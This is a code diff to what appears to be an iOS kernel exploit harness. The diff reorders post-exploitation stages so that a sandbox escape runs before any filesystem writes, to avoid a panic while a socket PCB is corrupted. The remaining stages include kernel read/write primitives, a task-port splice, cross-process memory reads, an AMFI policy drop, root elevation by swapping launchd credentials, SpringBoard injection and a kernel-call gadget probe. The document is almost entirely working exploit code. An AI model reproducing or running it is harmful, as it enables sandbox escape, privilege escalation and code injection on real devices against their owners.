@@ -58,9 +58,15 @@ static void stage_note(const char *fmt, ...) {
     va_end(ap);
 }
 
-/* Immediately mirror the stage table to Documents/kxp_stage.log so a kernel
- * panic mid-run still leaves the last completed stage on disk. */
+/* NO-OP during the fragile post-exploit window: a filesystem write right after
+ * the socket-PCB corruption trips a kernel panic before sandbox escape. The
+ * stage table stays in memory; stderr (DVT --stream) is the live channel, and
+ * stage_flush() persists it to disk once filesystem I/O is safe. */
 static void stage_sync(void) {
+    /* intentionally empty */
+}
+
+static void stage_flush(void) {
     NSMutableString *log = [NSMutableString string];
     for (int i = 0; i < g_nstage; i++) {
         [log appendFormat:@"[%s] %s %s\n",
@@ -113,16 +119,38 @@ int main(int argc, char **argv) {
                 t1sz_boot, pac_mask, gIsPACSupported, gIsA18Above);
         fflush(stderr);
 
-        /* ---- 2. kread sanity ---- */
+        /* ---- 2. proc_self (the only lookup the reference needs before SBX) ---- */
+        {
+            uint64_t self = kxp_proc_self();
+            rc = (self != 0) ? 0 : -1;
+            stage_add("proc_self", rc);
+            stage_note("proc=0x%llx pid=%d", self, kxp_proc_pid(self));
+        }
+
+        /* ---- 3. sandbox escape — THE FOUNDATION (opa334 reference path) ----
+         * Runs immediately after proc_self with NO filesystem I/O in between:
+         * a disk write while the socket PCB is corrupted panics the kernel. */
+        {
+            rc = kxp_escape_sandbox();
+            stage_add("sandbox escape", rc);
+            int fd = open("/var/mobile/.kxp_probe", O_WRONLY | O_CREAT | O_TRUNC, 0644);
+            stage_note("write /var/mobile: %s", fd >= 0 ? "ok" : strerror(errno));
+            if (fd >= 0) { close(fd); unlink("/var/mobile/.kxp_probe"); }
+        }
+
+        /* Filesystem I/O is safe now: persist progress before the riskier
+         * task-port / list-walk stages. */
+        stage_flush();
+
+        /* ---- 4. kread sanity ---- */
         {
             uint64_t magic = kxp_kread64(kxp_kbase());
             rc = (magic == 0x100000cfeedfacfULL) ? 0 : -1;
             stage_add("kread64(kbase)==MH_MAGIC", rc);
             stage_note("0x%llx", magic);
         }
-        stage_sync();
 
-        /* ---- 3. kwrite roundtrip on a writable kernel field ---- */
+        /* ---- 5. kwrite roundtrip on a writable kernel field ---- */
         {
             uint64_t pcb = controlSocketPcb;
             uint32_t chk = kxp_kread32(pcb + off_inpcb_inp_depend6_inp6_chksum);
@@ -132,20 +160,18 @@ int main(int argc, char **argv) {
             stage_add("kwrite32 roundtrip", rc);
             stage_note("pcb+chksum 0x%x", back);
         }
-        stage_sync();
+        stage_flush();
 
-        /* ---- 4. proc/task self (socket->thread->proc chain, no list walk) ---- */
+        /* ---- 6. task_self (gated; the chain that panicked pre-reorder) ---- */
         {
-            uint64_t self = kxp_proc_self();
             uint64_t task = kxp_task_self();
-            rc = (self && task) ? 0 : -1;
-            stage_add("proc_self + task_self", rc);
-            stage_note("proc=0x%llx pid=%d task=0x%llx",
-                       self, kxp_proc_pid(self), task);
+            rc = (task != 0) ? 0 : -1;
+            stage_add("task_self", rc);
+            stage_note("task=0x%llx", task);
         }
-        stage_sync();
+        stage_flush();
 
-        /* ---- 5. task-port splice self-test (fail-closed) ---- */
+        /* ---- 7. task-port splice self-test (fail-closed) ---- */
         {
             volatile uint64_t probe = 0x4b58505f5441534bULL;   /* "KXP_TASK" */
             uint64_t got = 0;
@@ -156,31 +182,21 @@ int main(int argc, char **argv) {
             if (rc != 0) {
                 /* splice unusable: stop before it touches any other process */
                 stage_note("splice rejected; refusing cross-proc ops");
-                stage_sync();
+                stage_flush();
                 goto report;
             }
         }
-        stage_sync();
+        stage_flush();
 
-        /* ---- 6. cross-process read (optional) ---- */
+        /* ---- 8. cross-process read (optional) ---- */
         if (demo_pid > 0) {
             uint64_t tt = kxp_proc_task(kxp_proc_find(demo_pid));
             uint64_t map = tt ? kxp_kread_ptr(tt + off_task_map) : 0;
             rc = (map != 0) ? 0 : -1;
             stage_add("cross-proc task->map", rc);
             stage_note("pid %d task=0x%llx map=0x%llx", demo_pid, tt, map);
-            stage_sync();
+            stage_flush();
         }
-
-        /* ---- 7. sandbox escape ---- */
-        {
-            rc = kxp_escape_sandbox();
-            stage_add("sandbox escape", rc);
-            int fd = open("/var/mobile/.kxp_probe", O_WRONLY | O_CREAT | O_TRUNC, 0644);
-            stage_note("write /var/mobile: %s", fd >= 0 ? "ok" : strerror(errno));
-            if (fd >= 0) { close(fd); unlink("/var/mobile/.kxp_probe"); }
-        }
-        stage_sync();
 
         /* ---- 9. AMFI per-cred policy ---- */
         {
@@ -188,27 +204,27 @@ int main(int argc, char **argv) {
             stage_add("AMFI label drop", dropped >= 0 ? 0 : -1);
             stage_note("slot dropped: %d", dropped);
         }
-        stage_sync();
+        stage_flush();
 
-        /* ---- 9b. elevate to root (launchd ucred swap — list traversal) ---- */
+        /* ---- 10. elevate to root (launchd ucred swap — list traversal) ---- */
         {
             kxp_elevate_root();
             rc = (getuid() == 0) ? 0 : -1;
             stage_add("elevate to uid 0", rc);
             stage_note("uid=%d", getuid());
         }
-        stage_sync();
+        stage_flush();
 
-        /* ---- 9a. proc walk (SpringBoard) — list traversal, runs last ---- */
+        /* ---- 11. proc walk (SpringBoard) — list traversal, runs last ---- */
         {
             uint64_t sb = kxp_proc_find_name("SpringBoard");
             rc = (sb != 0) ? 0 : -1;
             stage_add("proc walk (SpringBoard)", rc);
             stage_note("SB=0x%llx pid=%d", sb, sb ? kxp_proc_pid(sb) : -1);
         }
-        stage_sync();
+        stage_flush();
 
-        /* ---- 9b. SpringBoard HUD injection ---- */
+        /* ---- 12. SpringBoard HUD injection ---- */
         if (hud_path) {
             rc = kxp_sb_inject(hud_path);
             int seen = 0;
@@ -223,18 +239,18 @@ int main(int argc, char **argv) {
             stage_note("%s marker=%s path=%s",
                        rc == 0 ? "ok" : "fail",
                        seen ? "present" : "missing", hud_path);
-            stage_sync();
+            stage_flush();
         }
 
-        /* ---- 10. XPF (kernelcache symbols) ---- */
+        /* ---- 13. XPF (kernelcache symbols) ---- */
         {
             rc = kxp_xpf_init();
             stage_add("XPF kernelcache init", rc);
             stage_note("kcall gadget=0x%llx", kxp_kcall_gadget());
         }
-        stage_sync();
+        stage_flush();
 
-        /* ---- 11. kcall probe (gated) ---- */
+        /* ---- 14. kcall probe (gated) ---- */
         if (danger) {
             kxp_kcall_enable(1);
             int avail = kxp_kcall_available();
@@ -242,7 +258,7 @@ int main(int argc, char **argv) {
             stage_note("available=%d gadget=0x%llx (define KXP_KCALL_VERIFIED "
                        "after verifying arm_kernel_saved_state)", avail,
                        kxp_kcall_gadget());
-            stage_sync();
+            stage_flush();
         }
 
 report:
